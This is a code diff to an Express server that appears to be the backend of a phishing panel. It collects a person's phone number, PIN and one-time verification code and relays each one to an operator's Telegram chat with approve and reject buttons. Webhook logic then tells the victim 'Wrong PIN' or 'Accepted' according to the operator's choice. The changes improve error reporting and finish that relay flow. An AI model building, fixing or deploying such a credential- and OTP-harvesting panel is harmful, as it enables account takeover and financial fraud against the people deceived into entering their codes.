@@ -24,7 +24,10 @@ function makeRefCode() {
 
 async function telegramApi(method, payload) {
   const token = process.env.TELEGRAM_BOT_TOKEN;
-  if (!token) return null;
+  if (!token) {
+    console.error("Missing TELEGRAM_BOT_TOKEN");
+    return { ok: false, description: "Missing TELEGRAM_BOT_TOKEN" };
+  }
 
   const res = await fetch(`https://api.telegram.org/bot${token}/${method}`, {
     method: "POST",
@@ -44,10 +47,10 @@ function formatApplicationCard(session, stageText, eligibilityText = "pending") 
   const otpLine = session.codeSubmitted ? "••••••" : "";
 
   return (
-    `🔔 *Verification Request*\n` +
-    `👤 ${session.refCode}\n` +
-    `📞 ${session.phone}\n` +
-    `🔐 ${session.id}\n` +
+    `🔔 <b>Verification Request</b>\n` +
+    `👤 <code>${session.refCode}</code>\n` +
+    `📞 <code>${session.phone}</code>\n` +
+    `🔐 <code>${session.id}</code>\n` +
     `💌 VERIFICATION MESSAGE\n` +
     `🔢 OTP: ${otpLine}\n` +
     `🖋️ PIN: ${pinLine}\n` +
@@ -58,17 +61,20 @@ function formatApplicationCard(session, stageText, eligibilityText = "pending") 
 
 async function sendDecisionPrompt(session, stageType) {
   const chatId = process.env.TELEGRAM_CHAT_ID;
-  if (!chatId) return;
+  if (!chatId) {
+    console.error("Missing TELEGRAM_CHAT_ID");
+    return { ok: false, description: "Missing TELEGRAM_CHAT_ID" };
+  }
 
   const stageText =
     stageType === "PIN"
       ? "PIN submitted — awaiting admin decision"
       : "Verification code submitted — awaiting final decision";
 
-  await telegramApi("sendMessage", {
+  return telegramApi("sendMessage", {
     chat_id: chatId,
     text: formatApplicationCard(session, stageText, "pending"),
-    parse_mode: "Markdown",
+    parse_mode: "HTML",
     reply_markup: {
       inline_keyboard: [
         [
@@ -111,7 +117,11 @@ app.post("/api/submit-pin", async (req, res) => {
     session.status = "PENDING_PIN";
   }
 
-  await sendDecisionPrompt(session, "PIN");
+  const tgRes = await sendDecisionPrompt(session, "PIN");
+  if (tgRes && !tgRes.ok) {
+    return res.status(502).json({ error: `Telegram error: ${tgRes.description || "Failed to send"}` });
+  }
+
   return res.json({
     sessionId: session.id,
     refCode: session.refCode,
@@ -133,10 +143,10 @@ app.post("/api/resend-code", async (req, res) => {
     await telegramApi("sendMessage", {
       chat_id: chatId,
       text:
-        `🔔 *New verification message requested*\n` +
-        `👤 ${session.refCode}\n` +
-        `📞 ${session.phone}`,
-      parse_mode: "Markdown"
+        `🔔 <b>New verification message requested</b>\n` +
+        `👤 <code>${session.refCode}</code>\n` +
+        `📞 <code>${session.phone}</code>`,
+      parse_mode: "HTML"
     });
   }
 
@@ -157,7 +167,11 @@ app.post("/api/submit-code", async (req, res) => {
 
   session.codeSubmitted = true;
   session.status = "PENDING_CODE";
-  await sendDecisionPrompt(session, "CODE");
+  const tgRes = await sendDecisionPrompt(session, "CODE");
+  if (tgRes && !tgRes.ok) {
+    return res.status(502).json({ error: `Telegram error: ${tgRes.description || "Failed to send"}` });
+  }
+
   return res.json({
     sessionId: session.id,
     refCode: session.refCode,
@@ -211,4 +225,57 @@ app.post("/api/telegram-webhook", async (req, res) => {
   let eligibilitySummary = "pending";
 
   if (stageType === "PIN") {
-    if (action ===
+    if (action === "approve") {
+      session.status = "PIN_APPROVED";
+      alertToast = "✅ PIN Accepted";
+      stageSummary = "PIN accepted — client entering verification code";
+    } else {
+      session.status = "WRONG_PIN";
+      alertToast = "❌ Wrong PIN";
+      stageSummary = "Rejected — Wrong PIN shown to client";
+      eligibilitySummary = "rejected";
+    }
+  } else if (stageType === "CODE") {
+    if (action === "approve") {
+      session.status = "VERIFIED";
+      alertToast = "✅ Code Accepted";
+      stageSummary = "Accepted — client notified (<10 mins)";
+      eligibilitySummary = "approved";
+    } else {
+      session.status = "WRONG_CODE";
+      alertToast = "❌ Wrong verification code";
+      stageSummary = "Rejected — Wrong verification code shown to client";
+      eligibilitySummary = "rejected";
+    }
+  }
+
+  await telegramApi("answerCallbackQuery", {
+    callback_query_id: cb.id,
+    text: alertToast
+  });
+
+  await telegramApi("editMessageText", {
+    chat_id: cb.message.chat.id,
+    message_id: cb.message.message_id,
+    text: formatApplicationCard(session, stageSummary, eligibilitySummary),
+    parse_mode: "HTML",
+    reply_markup: { inline_keyboard: [] }
+  });
+
+  return res.sendStatus(200);
+});
+
+app.get("*", (req, res) => {
+  res.sendFile(path.join(__dirname, "index.html"));
+});
+
+app.listen(PORT, async () => {
+  console.log(`Server running on port ${PORT}`);
+  const externalUrl = process.env.RENDER_EXTERNAL_URL;
+  if (externalUrl && process.env.TELEGRAM_BOT_TOKEN) {
+    await telegramApi("setWebhook", {
+      url: `${externalUrl}/api/telegram-webhook`,
+      allowed_updates: ["callback_query", "message"]
+    });
+  }
+});
